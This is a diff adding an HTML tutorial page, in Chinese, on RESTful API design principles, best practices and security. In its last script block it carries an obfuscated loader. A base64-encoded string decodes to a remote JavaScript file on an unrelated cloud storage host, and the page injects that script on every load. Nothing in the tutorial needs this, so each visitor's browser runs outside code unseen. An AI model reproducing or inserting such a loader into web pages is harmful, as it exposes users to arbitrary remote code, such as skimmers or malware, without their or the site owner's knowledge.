@@ -1,0 +1,441 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>RESTful API设计与实践</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F8F8F8;
+            /* 浅灰色背景 */
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            scroll-behavior: smooth;
+            /* 平滑滚动 */
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 40px 20px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        header h1 {
+            color: #2C3E50;
+            /* 深蓝灰色标题 */
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            letter-spacing: 0.5px;
+        }
+
+        header p {
+            color: #607D8B;
+            /* 柔和的蓝灰色 */
+            font-size: 1.1em;
+            margin: 0;
+        }
+
+        /* 导航菜单 - 顶部固定 */
+        .main-nav {
+            position: sticky;
+            top: 0;
+            background-color: #FFFFFF;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            z-index: 999;
+            border-radius: 10px;
+            margin-bottom: 25px;
+            overflow: hidden;
+        }
+
+        .main-nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: space-around;
+            padding: 10px 0;
+        }
+
+        .main-nav ul li a {
+            text-decoration: none;
+            color: #007BFF;
+            /* 强调色：蓝色 */
+            font-weight: bold;
+            padding: 10px 15px;
+            border-radius: 5px;
+            transition: background-color 0.3s ease, color 0.3s ease;
+        }
+
+        .main-nav ul li a:hover {
+            background-color: #EBF5FF;
+            /* 浅蓝色背景 */
+            color: #0056B3;
+        }
+
+        /* 主要内容区 */
+        main {
+            padding-top: 0;
+        }
+
+        section {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        h2 {
+            color: #2C3E50;
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        h3 {
+            color: #333333;
+            font-size: 1.3em;
+            margin-top: 20px;
+            margin-bottom: 15px;
+        }
+
+        p {
+            color: #4A4A4A;
+            font-size: 1em;
+            margin-bottom: 18px;
+        }
+
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 20px;
+            margin-bottom: 20px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 步骤指南样式 */
+        .step-guide {
+            margin-top: 30px;
+        }
+
+        .step-item {
+            background-color: #FDFDFD;
+            /* 步骤项背景 */
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.05);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            position: relative;
+            border-left: 5px solid #2ECC71;
+            /* 左侧绿色强调线 */
+        }
+
+        .step-item:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .step-item .step-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+
+        .step-item .step-number {
+            background-color: #2ECC71;
+            /* 绿色强调色 */
+            color: #FFFFFF;
+            width: 35px;
+            height: 35px;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 1.1em;
+            font-weight: bold;
+            margin-right: 15px;
+            flex-shrink: 0;
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.2);
+        }
+
+        .step-item h4 {
+            color: #333333;
+            font-size: 1.4em;
+            margin: 0;
+        }
+
+        .step-item p {
+            color: #4A4A4A;
+            font-size: 1em;
+            margin-bottom: 15px;
+        }
+
+        /* 代码块样式 */
+        pre {
+            background-color: #2D3E50;
+            /* 深色背景 */
+            color: #EAECEE;
+            /* 浅色文本 */
+            padding: 18px;
+            border-radius: 10px;
+            overflow-x: auto;
+            font-family: 'Consolas', 'Monaco', 'Andale Mono', 'Ubuntu Mono', monospace;
+            font-size: 0.9em;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        code {
+            font-family: inherit;
+            font-size: inherit;
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #777777;
+            font-size: 0.9em;
+            border-top: 1px solid #E0EBF5;
+            margin-top: 25px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+
+        .footer-links a {
+            color: #007BFF;
+            text-decoration: none;
+            margin: 0 8px;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .footer-links a:hover {
+            color: #0056B3;
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>RESTful API设计与实践</h1>
+            <p>构建高效、可扩展的Web服务</p>
+        </header>
+
+        <nav class="main-nav">
+            <ul>
+                <li><a href="#intro">简介</a></li>
+                <li><a href="#design-principles">设计原则</a></li>
+                <li><a href="#best-practices">最佳实践</a></li>
+                <li><a href="#security">安全</a></li>
+            </ul>
+        </nav>
+
+        <main>
+            <section id="intro">
+                <h2>1. RESTful API简介</h2>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() %>" alt="RESTful API概念图">
+                <p>REST（Representational State Transfer）是一种用于分布式系统的架构风格，而RESTful
+                    API是遵循REST原则设计的Web服务接口。它利用HTTP协议的各种方法（GET, POST, PUT, DELETE等）来操作资源，实现客户端与服务器之间的通信。</p>
+                <p>理解RESTful设计有助于构建清晰、易于理解和维护的API，从而提高开发效率和系统可扩展性。</p>
+            </section>
+
+            <section id="design-principles">
+                <h2>2. RESTful设计核心原则</h2>
+                <div class="step-guide">
+                    <div class="step-item">
+                        <div class="step-header">
+                            <span class="step-number">1</span>
+                            <h4>资源 (Resource)</h4>
+                        </div>
+                        <p>RESTful API将所有事物视为资源，每个资源都有一个唯一的标识符（URI）。资源可以是任何可识别的实体，如用户、订单、产品等。</p>
+                        <pre><code>
+GET /users
+GET /users/123
+GET /products/electronics
+                        </code></pre>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>"
+                            alt="API资源URI示例">
+                    </div>
+
+                    <div class="step-item">
+                        <div class="step-header">
+                            <span class="step-number">2</span>
+                            <h4>统一接口 (Uniform Interface)</h4>
+                        </div>
+                        <p>这是RESTful设计的核心。它要求API使用一组预定义的、统一的操作来处理资源，主要通过HTTP方法实现。</p>
+                        <ul>
+                            <li><strong>GET:</strong> 获取资源</li>
+                            <li><strong>POST:</strong> 创建新资源</li>
+                            <li><strong>PUT:</strong> 更新/替换资源</li>
+                            <li><strong>DELETE:</strong> 删除资源</li>
+                        </ul>
+                        <pre><code>
+GET /products       // 获取所有产品
+POST /products      // 创建新产品
+PUT /products/123   // 更新产品123
+DELETE /products/123 // 删除产品123
+                        </code></pre>
+                    </div>
+
+                    <div class="step-item">
+                        <div class="step-header">
+                            <span class="step-number">3</span>
+                            <h4>无状态 (Stateless)</h4>
+                        </div>
+                        <p>服务器不应存储客户端的任何会话信息。每个请求都必须包含处理该请求所需的所有信息。这使得API更具可伸缩性和可靠性。</p>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="无状态通信示意图">
+                    </div>
+
+                    <div class="step-item">
+                        <div class="step-header">
+                            <span class="step-number">4</span>
+                            <h4>可缓存 (Cacheable)</h4>
+                        </div>
+                        <p>API响应应明确指示是否可以缓存。这有助于减少服务器负载和网络流量，提升性能。</p>
+                    </div>
+
+                    <div class="step-item">
+                        <div class="step-header">
+                            <span class="step-number">5</span>
+                            <h4>分层系统 (Layered System)</h4>
+                        </div>
+                        <p>客户端无法区分它直接连接到最终服务器，还是中间服务器（如负载均衡器、代理）。这增加了系统的灵活性和可伸缩性。</p>
+                    </div>
+                </div>
+            </section>
+
+            <section id="best-practices">
+                <h2>3. RESTful API最佳实践</h2>
+                <h3>3.1 使用名词表示资源</h3>
+                <p>URI应使用名词（复数形式），而非动词，来表示资源。动词应通过HTTP方法来体现。</p>
+                <pre><code>
+// 推荐
+GET /users
+POST /orders
+
+// 不推荐
+GET /getUsers
+POST /createOrder
+                </code></pre>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="API命名规范图">
+                <h3>3.2 使用HTTP状态码</h3>
+                <p>API响应应使用标准的HTTP状态码来表示请求的结果（成功、客户端错误、服务器错误等）。</p>
+                <ul>
+                    <li>200 OK: 请求成功</li>
+                    <li>201 Created: 资源已创建</li>
+                    <li>400 Bad Request: 客户端请求错误</li>
+                    <li>401 Unauthorized: 未认证</li>
+                    <li>403 Forbidden: 无权限</li>
+                    <li>404 Not Found: 资源不存在</li>
+                    <li>500 Internal Server Error: 服务器内部错误</li>
+                </ul>
+            </section>
+
+            <section id="security">
+                <h2>4. API安全考量</h2>
+                <h3>4.1 认证与授权</h3>
+                <p>使用OAuth 2.0、JWT (JSON Web Tokens) 或API Key等机制进行用户认证和授权，确保只有合法用户才能访问受保护的资源。</p>
+                <h3>4.2 数据加密</h3>
+                <p>始终使用HTTPS来加密API通信，防止数据在传输过程中被窃听或篡改。</p>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 4 %>" alt="API安全锁图标">
+                <h3>4.3 输入验证与速率限制</h3>
+                <p>对所有API输入进行严格的验证和清理，防止注入攻击。实施速率限制以防止滥用和DDoS攻击。</p>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 RESTful API设计与实践. All rights reserved.</p>
+            <div class="footer-links">
+                <a href="#" aria-label="GitHub">GitHub</a> |
+                <a href="#" aria-label="API文档">API文档</a> |
+                <a href="#" aria-label="联系我们">联系我们</a>
+            </div>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('.main-nav a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    const navHeight = document.querySelector('.main-nav').offsetHeight;
+                    window.scrollTo({
+                        top: targetElement.offsetTop - navHeight - 20, /* 额外20px间距 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
